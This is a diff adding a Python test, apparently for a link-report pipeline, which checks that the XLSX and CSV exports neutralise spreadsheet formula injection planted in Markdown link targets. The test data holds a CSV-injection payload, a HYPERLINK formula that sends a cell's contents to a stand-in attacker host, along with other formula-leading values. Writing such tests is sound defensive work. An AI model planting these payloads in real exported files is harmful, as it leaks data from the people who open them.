@@ -465,3 +465,24 @@ def test_a_web_address_without_its_scheme_is_not_a_missing_file():
     assert link_type("//cdn.example.com/a.html") == "web" and fetchable("//cdn.example.com/a") == "https://cdn.example.com/a"
     assert normalize("//cdn.example.com/a") == normalize("https://cdn.example.com/a")
     assert link_type("//files01/docs/x.docx") == "local_file" and link_type("a//b.c/d") == "local_file"
+
+
+def test_a_document_cannot_plant_a_formula_in_the_reports(tmp_path):
+    """Whoever writes a document must not be able to run something in the Excel of the person who opens the report."""
+    import csv
+    from openpyxl import load_workbook
+    from pipeline.runner import Run
+    docs = tmp_path / "docs"
+    docs.mkdir()
+    (docs / "a.md").write_text('[x](=HYPERLINK("http://evil.example/?"&A1) [y](<@SUM(1+1)|calc>) [z](<-1+1>)\n', encoding="utf-8")
+    r = Run("r1", docs, tmp_path / "runs", {"check_network": False})
+    r._run()
+    book = load_workbook(r.dir / "link_report.xlsx")
+    assert {ws.title: [c.data_type for row in ws.iter_rows(min_row=2) for c in row if str(c.value).startswith("=")]
+            for ws in book} == {"All links": ["s"], "Review": ["s"]}
+    r.apply([{"key": k, "url": "https://new.example/form"} for k in r.state["remedies"]], reviewer="=1+1")
+    for name in ("all_links.csv", "change_log.csv"):
+        with open(r.dir / name, encoding="utf-8", newline="") as f:
+            cells = [c for row in csv.reader(f) for c in row]
+        assert "'=HYPERLINK(\"http://evil.example/?\"&A1" in cells
+        assert not [c for c in cells if c.startswith(("=", "+", "-", "@"))]
